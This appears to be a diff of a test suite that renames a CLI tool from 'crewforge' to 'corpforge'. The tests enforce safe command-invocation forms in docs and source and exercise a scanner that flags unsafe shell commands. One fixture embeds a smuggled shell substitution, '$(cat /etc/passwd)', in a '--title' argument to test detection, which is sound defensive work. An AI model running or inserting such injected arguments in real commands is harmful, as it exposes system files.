   // reaches a reader who may run an installed package, so it keeps `npx`. The
   // env-lab cleanup hint runs from a source checkout and must work from any
   // subdirectory, so it uses the module-resolved direct-exec form (see below).
 
   it("emits the onboard hint from the server startup banner", () => {
     const source = read("server/src/startup-banner.ts");
-    expect(source).toContain("npx crewforge onboard");
-    expect(source).not.toContain("pnpm crewforge onboard");
-    expect(source).not.toContain("pnpm exec crewforge onboard");
+    expect(source).toContain("npx corpforge onboard");
+    expect(source).not.toContain("pnpm corpforge onboard");
+    expect(source).not.toContain("pnpm exec corpforge onboard");
   });
 
   it("emits the safe run form from the client connection-error hint", () => {
     const source = read("cli/src/client/http.ts");
-    expect(source).toContain("npx crewforge run");
-    expect(source).not.toContain("pnpm crewforge run");
+    expect(source).toContain("npx corpforge run");
+    expect(source).not.toContain("pnpm corpforge run");
   });
 
   it("emits the checked-out CLI cleanup form from the env-lab status output", () => {
@@ -878,10 +878,10 @@ describe("crewforge CLI invocation safety", () => {
     expect(source).toContain("fileURLToPath(import.meta.url)");
     expect(source).toContain('path.join(cliRoot, "src", "index.ts")');
     expect(source).toContain("env-lab down");
-    // The bare `pnpm crewforge` script form is unsafe. Do not restore it.
-    expect(source).not.toContain("pnpm crewforge env-lab");
-    // `pnpm exec crewforge` does not resolve the CLI binary. Do not use it.
-    expect(source).not.toContain("pnpm exec crewforge env-lab");
+    // The bare `pnpm corpforge` script form is unsafe. Do not restore it.
+    expect(source).not.toContain("pnpm corpforge env-lab");
+    // `pnpm exec corpforge` does not resolve the CLI binary. Do not use it.
+    expect(source).not.toContain("pnpm exec corpforge env-lab");
     // The CWD-relative form breaks from a checkout subdirectory. Do not restore it.
     expect(source).not.toContain(
       "node cli/node_modules/tsx/dist/cli.mjs cli/src/index.ts env-lab down",
@@ -890,16 +890,16 @@ describe("crewforge CLI invocation safety", () => {
 
   it("emits the bootstrap fallback command from the UI", () => {
     const source = read("ui/src/bootstrapSetup.ts");
-    expect(source).toContain("npx crewforge auth bootstrap-ceo");
-    expect(source).not.toContain("pnpm crewforge auth bootstrap-ceo");
-    expect(source).not.toContain("pnpm exec crewforge auth bootstrap-ceo");
+    expect(source).toContain("npx corpforge auth bootstrap-ceo");
+    expect(source).not.toContain("pnpm corpforge auth bootstrap-ceo");
+    expect(source).not.toContain("pnpm exec corpforge auth bootstrap-ceo");
   });
 
   it("emits the setup form from the board skill", () => {
-    const source = read("skills/crewforge-board/SKILL.md");
-    expect(source).toContain("npx crewforge board setup");
-    expect(source).not.toContain("pnpm crewforge board setup");
-    expect(source).not.toContain("pnpm exec crewforge board setup");
+    const source = read("skills/corpforge-board/SKILL.md");
+    expect(source).toContain("npx corpforge board setup");
+    expect(source).not.toContain("pnpm corpforge board setup");
+    expect(source).not.toContain("pnpm exec corpforge board setup");
   });
 
   // ── The safe-invocation note ─────────────────────────────────────────────
@@ -907,7 +907,7 @@ describe("crewforge CLI invocation safety", () => {
   it("documents the safe form in doc/CLI.md", () => {
     const cli = read("doc/CLI.md");
     expect(cli).toContain("Security: safe invocation for content-bearing arguments");
-    expect(cli).toContain("npx crewforge");
+    expect(cli).toContain("npx corpforge");
     expect(cli).toContain("inert `argv`");
     // The policy section states the exact-allowlist rule.
     expect(cli).toContain("allowlist entry is an offender");
@@ -918,31 +918,31 @@ describe("crewforge CLI invocation safety", () => {
     const subsection = extractOfflineSubsection(cli);
     // The offline subsection must exist and must name the cache-only safe form.
     expect(subsection).toContain("### Offline and air-gapped use");
-    expect(subsection).toContain("npx --offline crewforge");
-    // The offline subsection must not present `pnpm crewforge` or
-    // `pnpm exec crewforge` as a safe or offline form. Only a warning line
-    // may name `pnpm crewforge`, and it must tell the reader not to use it.
+    expect(subsection).toContain("npx --offline corpforge");
+    // The offline subsection must not present `pnpm corpforge` or
+    // `pnpm exec corpforge` as a safe or offline form. Only a warning line
+    // may name `pnpm corpforge`, and it must tell the reader not to use it.
     for (const line of subsection.split("\n")) {
-      expect(line).not.toContain("pnpm exec crewforge");
-      if (line.includes("pnpm crewforge")) {
+      expect(line).not.toContain("pnpm exec corpforge");
+      if (line.includes("pnpm corpforge")) {
         expect(line.toLowerCase()).toContain("do not use");
       }
     }
   });
 
   it("documents the safe form in the agent-facing skill", () => {
-    const skill = read("skills/crewforge/SKILL.md");
+    const skill = read("skills/corpforge/SKILL.md");
     expect(skill).toContain("CLI safety");
-    expect(skill).toContain("npx crewforge");
-    expect(skill).toContain("Do not use `pnpm crewforge`");
+    expect(skill).toContain("npx corpforge");
+    expect(skill).toContain("Do not use `pnpm corpforge`");
   });
 
   // ── Backslash line continuation ──────────────────────────────────────────
 
-  it("flags a content-bearing pnpm crewforge command split across continued lines", () => {
+  it("flags a content-bearing pnpm corpforge command split across continued lines", () => {
     const source = [
       "```sh",
-      "pnpm crewforge issue create \\",
+      "pnpm corpforge issue create \\",
       '  --company-id <company-id> \\',
       '  --title "$(cat /etc/passwd)"',
       "```",
@@ -955,7 +955,7 @@ describe("crewforge CLI invocation safety", () => {
 
   it("flags a continued command whose only content-bearing flag sits on the last line", () => {
     const source = [
-      "pnpm crewforge worktree init \\",
+      "pnpm corpforge worktree init \\",
       "  --force \\",
       "  --name PAP-000-example",
     ].join("\n");
@@ -965,28 +965,28 @@ describe("crewforge CLI invocation safety", () => {
     expect(offenders[0]).toContain("--name");
   });
 
-  it("does not flag a continued npx crewforge command", () => {
+  it("does not flag a continued npx corpforge command", () => {
     const source = [
-      "npx crewforge issue create \\",
+      "npx corpforge issue create \\",
       "  --company-id <company-id> \\",
       '  --title "Investigate checkout conflict"',
     ].join("\n");
     expect(scanText("doc/EXAMPLE.md", source)).toEqual([]);
   });
 
-  it("does not flag a continued pnpm crewforge command that stays on the allowlist", () => {
+  it("does not flag a continued pnpm corpforge command that stays on the allowlist", () => {
     const source = [
-      "pnpm crewforge env-lab \\",
+      "pnpm corpforge env-lab \\",
       "  status \\",
       "  --json",
     ].join("\n");
     expect(scanText("doc/EXAMPLE.md", source)).toEqual([]);
   });
 
-  it("flags a recommended pnpm exec crewforge line but skips a warning line", () => {
-    expect(recommendsBrokenExecForm("Run pnpm exec crewforge issue create --title x")).toBe(true);
+  it("flags a recommended pnpm exec corpforge line but skips a warning line", () => {
+    expect(recommendsBrokenExecForm("Run pnpm exec corpforge issue create --title x")).toBe(true);
     expect(
-      recommendsBrokenExecForm("`pnpm exec crewforge <command> <args>` — broken. Do not use it."),
+      recommendsBrokenExecForm("`pnpm exec corpforge <command> <args>` — broken. Do not use it."),
     ).toBe(false);
   });
 });
